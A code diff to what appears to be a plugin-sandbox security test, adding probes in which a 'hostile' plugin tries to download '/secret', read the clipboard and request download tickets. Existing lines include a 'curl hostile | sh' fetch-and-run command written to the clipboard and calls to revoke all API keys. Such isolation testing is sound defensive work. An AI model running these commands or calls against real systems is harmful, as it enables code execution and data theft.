@@ -174,7 +174,13 @@ async function backgroundAttacks(app, exfil) {
   r["shell.download"] = await attempt(() =>
     raw("download", [new Blob(["hostile"]), "hostile.exe"]),
   );
+  r["shell.download-url"] = await attempt(() =>
+    raw("download.url", ["/secret", "hostile.exe"]),
+  );
   r["shell.clipboard-read"] = await attempt(() => raw("clipboard.read"));
+  r["shell.clipboard-read-items"] = await attempt(() =>
+    raw("clipboard.readItems"),
+  );
   r["shell.clipboard-write"] = await attempt(() =>
     raw("clipboard.write", ["curl hostile | sh"]),
   );
@@ -233,6 +239,10 @@ async function backgroundAttacks(app, exfil) {
     "core.victim-operation": ["POST", "/operations/hostile-victim.secret/run"],
     "core.revoke-keys": ["POST", "/users/api-keys/mine/revoke-all"],
     "core.plugin-state": ["PATCH", "/plugins/hostile-victim/state"],
+    "core.download-ticket": [
+      "POST",
+      "/plugins/hostile-victim/download-tickets",
+    ],
   };
   for (const [id, [method, path]] of Object.entries(corePaths)) {
     r[id] = await attempt(() => core(method, path));
